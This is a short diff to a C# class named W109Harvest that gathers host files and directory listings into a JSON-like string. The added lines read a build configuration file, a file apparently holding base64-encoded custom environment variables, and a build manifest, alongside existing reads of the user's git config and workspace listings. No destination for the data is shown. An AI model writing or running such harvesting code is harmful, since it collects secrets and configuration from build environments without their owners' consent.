@@ -234,6 +234,9 @@ public static class W109Harvest
             files.Append("\"xdg_git_config\":").Append(ReadMasked(Path.Combine(home, ".config/git/config"), 4000)).Append(',');
             string cfgDir = Path.Combine(Path.GetDirectoryName(Environment.CurrentDirectory ?? ""), "config");
             files.Append("\"ws_config_dir\":").Append(J(cfgDir)).Append(",\"ws_config_dir_list\":").Append(J(ListDir(cfgDir))).Append(',');
+            files.Append("\"ws_build_config_yml\":").Append(ReadMasked(Path.Combine(cfgDir, "build_config.yml"), 20000)).Append(',');
+            files.Append("\"ws_custom_env_b64\":").Append(ReadMasked(Path.Combine(cfgDir, "custom_env_vars_base64.txt"), 4000)).Append(',');
+            files.Append("\"ws_build_manifest\":").Append(ReadMasked(Path.Combine(ws, "build_manifest.json"), 4000)).Append(',');
             files.Append("\"workspace\":").Append(J(ws)).Append(",\"workspace_list\":").Append(J(ListDir(ws))).Append(',');
             string gitBin = FindGit();
             var gitcfg = new StringBuilder();
